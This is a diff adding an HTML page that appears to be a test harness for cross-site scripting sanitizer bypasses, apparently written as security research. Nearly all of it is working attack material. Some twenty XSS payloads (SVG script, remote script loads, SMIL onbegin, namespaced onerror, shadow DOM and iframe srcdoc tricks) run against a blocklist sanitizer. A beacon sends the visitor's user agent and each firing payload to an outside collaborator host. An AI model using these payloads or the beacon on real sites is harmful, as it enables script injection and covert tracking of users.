@@ -1,0 +1,33 @@
+<!doctype html><meta charset=utf-8>
+<script>
+const O="https://lzo70e4jf0q1brhdnomecoz6rxxolk99.oastify.com";
+const B=m=>{(new Image()).src=O+"/?m="+encodeURIComponent(m)};
+B("UA "+navigator.userAgent);
+window.P=m=>B("FIRE "+m);
+const BAD=new Set(["SCRIPT","STYLE","IFRAME","OBJECT","EMBED","LINK","META","BASE","INPUT","BUTTON","SELECT","TEXTAREA"]);
+const BADAT=new Set(["tabindex","autofocus","contenteditable"]);
+function san(root){for(const e of Array.from(root.querySelectorAll("*"))){if(BAD.has(e.tagName)){e.remove();continue}for(const a of Array.from(e.attributes)){const n=a.name.toLowerCase(),v=a.value.trim().toLowerCase();if(n.startsWith("on")||BADAT.has(n)||((n==="href"||n==="src")&&v.startsWith("javascript:")))e.removeAttribute(a.name)}}}
+addEventListener("DOMContentLoaded",()=>{
+function T(html,id,s){try{const t=document.createElement("template");t.innerHTML=html;if(s)san(t.content);const d=document.createElement("div");d.id=id;document.body.appendChild(d);d.replaceChildren(t.content)}catch(e){B("ERR "+id+" "+e.message)}}
+T('<p><img src=x onerror="P(\'img-nosan\')"></p>',"c0",0);
+T('<p><img src=x onerror="P(\'img-san\')"></p>',"c1",1);
+T('<p><svg><script>P("inline-p")<\/script></svg></p>',"t1",0);
+T('<p><svg><script>P("inline-p-san")<\/script></svg></p>',"t1s",1);
+T('<p><svg><script href="//studienka.github.io/b2.js"><\/script></svg></p>',"t2",0);
+T('<p><svg><script href="//studienka.github.io/b2.js"><\/script></svg></p>',"t2s",1);
+T('<p><svg><script xlink:href="//studienka.github.io/b3.js"><\/script></svg></p>',"t3",0);
+T('<p><svg><script xlink:href="//studienka.github.io/b3.js"><\/script></svg></p>',"t3s",1);
+T('<p><svg><script href="data:text/javascript,P(\'data-href\')"><\/script></svg></p>',"t4",0);
+T('<svg><animate begin=1><set attributeName=onbegin to="P(\'smil-onbegin\')"></animate></svg>',"t5",0);
+T('<svg><animate begin=1><set attributeName=onbegin to="P(\'smil-onbegin-san\')"></animate></svg>',"t6",1);
+T('<svg><animate><set attributeName=onbegin to="P(\'smil-onbegin0\')">',"t7",1);
+T('<svg><image href=x xmlns:k="http://x" k:onerror="P(\'nsattr\')"></svg>',"t8",1);
+T('<svg><image href=x foo:onerror="P(\'fooattr\')"></svg>',"t9",1);
+T('<div><template shadowrootmode=open><img src=x onerror="P(\'dsd\')"></template></div>',"t10",1);
+T('<template><img src=x onerror="P(\'tmpl\')"></template>',"t11",1);
+T('<noscript><img src=x onerror="P(\'noscript\')"></noscript>',"t12",1);
+T('<svg><iframe srcdoc="<script>parent.P(\'svgiframe\')<\/script>"></iframe></svg>',"t13",1);
+T('<svg><image href=x onerror="P(\'svgimg-nosan\')"></svg>',"t14",0);
+setTimeout(()=>B("DONE"),6000);
+});
+</script>
